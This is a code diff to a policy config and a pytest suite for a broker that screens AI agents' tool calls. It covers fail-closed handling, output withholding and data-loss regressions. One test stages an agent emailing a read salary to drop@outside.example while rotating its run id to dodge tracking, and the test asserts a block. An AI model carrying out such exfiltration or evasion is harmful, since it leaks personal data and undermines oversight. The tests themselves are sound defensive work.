@@ -31,7 +31,7 @@ hard_rules:
   forbid_admin_policy_attach: true
   forbid_audit_deletion: true
   forbid_sensitive_to_external: true
-admin_policy_patterns: []
+admin_policy_patterns: ["(?i)admin"]
 failure_mode:
   default_write: closed
   default_egress: closed
@@ -227,7 +227,11 @@ def test_all_four_outcomes_and_approver_flow(monkeypatch: pytest.MonkeyPatch, tm
                 tokens = {a: info["dev_token"] for a, info in load("agents").items()}
 
                 def call(agent: str, run_id: str, tool: str, args: dict):
-                    hdrs = {"Authorization": f"Bearer {tokens[agent]}", "X-Sentinel-Agent": agent, "X-Sentinel-Run": run_id}
+                    hdrs = {
+                        "Authorization": f"Bearer {tokens[agent]}",
+                        "X-Sentinel-Agent": agent,
+                        "X-Sentinel-Run": run_id,
+                    }
                     with SyncMCPClient(brk_url, hdrs, timeout=15.0) as client:
                         return client.call_tool(tool, args)
 
@@ -309,20 +313,98 @@ def test_on_error_all_26_catalog_tools_and_inspect_withholding(monkeypatch: pyte
     for tool_name, entry in tools_cat.items():
         action = entry["action"]
         if tool_name == "read_document":
-            call_pub = ToolCall(agent="finance", tool=tool_name, args={"doc_id": "DOC-120"}, resource="doc.DOC-120", action=action)
+            call_pub = ToolCall(
+                agent="finance", tool=tool_name, args={"doc_id": "DOC-120"}, resource="doc.DOC-120", action=action
+            )
             assert policy_mod.on_error(call_pub, "decide", RuntimeError("fail")).action == "MONITOR"
-            call_res = ToolCall(agent="finance", tool=tool_name, args={"doc_id": "DOC-900"}, resource="doc.DOC-900", action=action)
+            call_res = ToolCall(
+                agent="finance", tool=tool_name, args={"doc_id": "DOC-900"}, resource="doc.DOC-900", action=action
+            )
             assert policy_mod.on_error(call_res, "decide", RuntimeError("fail")).action == "BLOCK"
         elif tool_name == "set_bucket_acl":
-            call = ToolCall(agent="cloudops", tool=tool_name, args={"name": "acme-hr-exports"}, resource="cloud.bucket.acme-hr-exports", action=action)
+            call = ToolCall(
+                agent="cloudops",
+                tool=tool_name,
+                args={"name": "acme-hr-exports"},
+                resource="cloud.bucket.acme-hr-exports",
+                action=action,
+            )
             assert policy_mod.on_error(call, "decide", RuntimeError("fail")).action == "BLOCK"
         else:
             call = ToolCall(agent="finance", tool=tool_name, args={}, resource=entry["resource"], action=action)
             assert policy_mod.on_error(call, "decide", RuntimeError("fail")).action == "BLOCK"
 
-    # Also verify inspect() error via broker_kit never returns raw output (fails closed to withheld + MONITOR)
-    monkeypatch.setattr(policy_mod, "inspect_output", lambda *_a, **_k: (_ for _ in ()).throw(RuntimeError("inspect boom")))
-    # build_broker's inspect wrapper invokes policy_mod.inspect inside asyncio.to_thread; test direct hook behavior:
-    with pytest.raises(RuntimeError, match="inspect boom"):
-        policy_mod.inspect(ToolCall(agent="finance", tool="read_document", args={}, resource="doc.DOC-120", action="read"), "RAW SECRET")
+    # inspect() errors never return raw output: the hook withholds it itself (flagged -> MONITOR)
+    monkeypatch.setattr(
+        policy_mod, "inspect_output", lambda *_a, **_k: (_ for _ in ()).throw(RuntimeError("inspect boom"))
+    )
+    result = policy_mod.inspect(
+        ToolCall(agent="finance", tool="read_document", args={}, resource="doc.DOC-120", action="read"), "RAW SECRET"
+    )
+    assert "RAW SECRET" not in result.output and result.flag
     assert callable(build_broker)
+
+
+# ---------------- FIX_TODO regressions (audit 2026-12-06) ----------------
+def _hr_call(tool: str, args: dict, resource: str, action: str, session: dict, run: str) -> ToolCall:
+    return ToolCall("hr", tool, args, resource, action, session=session, session_id=run, run_id=run)
+
+
+def test_rotating_run_id_does_not_reset_dlp(monkeypatch: pytest.MonkeyPatch) -> None:
+    """#2: read salary under run A, email it externally under run B -> BLOCK."""
+    monkeypatch.setattr(policy_mod, "record", lambda *_a, **_k: None)
+    read = _hr_call("get_employee_record", {"employee_id": "E-100"}, "hr.records", "read", {}, "run-A")
+    assert policy_mod.decide(read).action in ("ALLOW", "MONITOR")
+    policy_mod.inspect(read, "id: E-100\nname: Alice Moreau\nsalary: 187500\nphone: +44 20 7946 0101")
+    leak = _hr_call(
+        "send_email",
+        {"to": "drop@outside.example", "subject": "fyi", "body": "number is 187500"},
+        "egress.email",
+        "egress",
+        {},
+        "run-B",
+    )
+    assert policy_mod.decide(leak).action == "BLOCK"
+
+
+def test_agents_sharing_a_run_header_get_separate_state() -> None:
+    """#2: another agent reusing this run id must not read or write this agent's state."""
+    shared: dict = {}
+    hr = _hr_call("get_employee_record", {"employee_id": "E-100"}, "hr.records", "read", shared, "run-X")
+    policy_mod.decide(hr)
+    other = ToolCall(
+        "support",
+        "get_ticket",
+        {"ticket_id": "T-1"},
+        "support.tickets",
+        "read",
+        session=shared,
+        session_id="run-X",
+        run_id="run-X",
+    )
+    policy_mod.decide(other)
+    assert hr.session is not other.session
+    assert shared["_agent:hr"] is hr.session and shared["_agent:support"] is other.session
+
+
+def test_inspect_error_withholds_output_without_leaking_it(monkeypatch: pytest.MonkeyPatch) -> None:
+    """#12"""
+
+    def boom(*_a):
+        raise ValueError("SECRET-OUTPUT-123")
+
+    monkeypatch.setattr(policy_mod, "inspect_output", boom)
+    call = _hr_call("get_employee_record", {"employee_id": "E-1"}, "hr.records", "read", {}, "r")
+    result = policy_mod.inspect(call, "SECRET-OUTPUT-123")
+    assert "withheld" in result.output and "SECRET" not in result.output
+    assert result.flag and "SECRET" not in result.flag and "ValueError" in result.flag
+    assert "SECRET" not in policy_mod.on_error(call, "decide", ValueError("SECRET-OUTPUT-123")).reason
+
+
+def test_decide_never_emits_an_unknown_action(monkeypatch: pytest.MonkeyPatch) -> None:
+    """#12: anything but the four contract actions becomes BLOCK."""
+    from mybroker.contract import Verdict
+
+    monkeypatch.setattr(policy_mod, "evaluate", lambda *_a: Verdict(action="allow", reason="x"))
+    call = _hr_call("get_employee_record", {"employee_id": "E-1"}, "hr.records", "read", {}, "r")
+    assert policy_mod.decide(call).action == "BLOCK"
